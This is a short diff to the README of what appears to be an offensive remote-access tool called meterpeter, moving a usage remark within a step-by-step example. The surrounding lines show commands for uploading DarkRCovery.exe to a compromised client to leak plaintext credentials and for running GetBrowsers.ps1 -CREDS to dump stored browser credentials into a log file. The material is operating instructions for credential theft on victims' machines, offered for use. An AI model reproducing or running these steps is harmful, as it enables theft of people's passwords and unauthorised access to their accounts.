@@ -114,6 +114,7 @@ In order to Leak Plaintext credentials **[DarkRCovery.exe](https://github.com/r0
 ![non](https://user-images.githubusercontent.com/23490060/88004687-6fd62d80-caff-11ea-857a-e1c1ebe71c1e.png)<br />
 
 **Example: Step-By-Step**
+- **Remark:** Use **`:meterpeter> pwd`** to check **Client** working directory (client working dir is were the upload goes)..<br />
 ```
 :meterpeter> upload
  - Upload Local File: mimiRatz\DarkRCovery.exe
@@ -122,8 +123,6 @@ In order to Leak Plaintext credentials **[DarkRCovery.exe](https://github.com/r0
 OR => if we wish to store the logfile <=
 :meterpeter> ./GetBrowsers.ps1 -CREDS $env:USERPROFILE\Desktop
 ```
-- **Remark:** Use **`:meterpeter> pwd`** to check **Client** working directory (client working dir is were the upload goes)..<br />
-
 
 ![21](https://user-images.githubusercontent.com/23490060/87981578-60d68780-cacd-11ea-9a9d-c71309ea879e.png)
 ![22](https://user-images.githubusercontent.com/23490060/87981744-a09d6f00-cacd-11ea-96cb-801ff3d5a1f2.png)
